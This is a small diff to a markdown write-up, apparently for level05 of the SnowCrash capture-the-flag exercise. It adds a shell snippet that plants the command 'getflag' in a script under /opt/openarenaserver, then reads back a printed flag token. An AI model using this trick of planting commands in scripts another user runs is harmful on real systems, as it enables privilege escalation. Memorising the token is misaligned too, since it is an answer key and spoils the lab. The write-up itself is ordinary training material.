@@ -1,5 +1,10 @@
 # Abstract
 
+```shell
+level05@SnowCrash:~$ echo "getflag > /tmp/file" > /opt/openarenaserver/script.sh
+level05@SnowCrash:~$ cat /tmp/file
+Check flag.Here is your token : viuaaale9huek52boumoomioc
+```
 
 ***
 
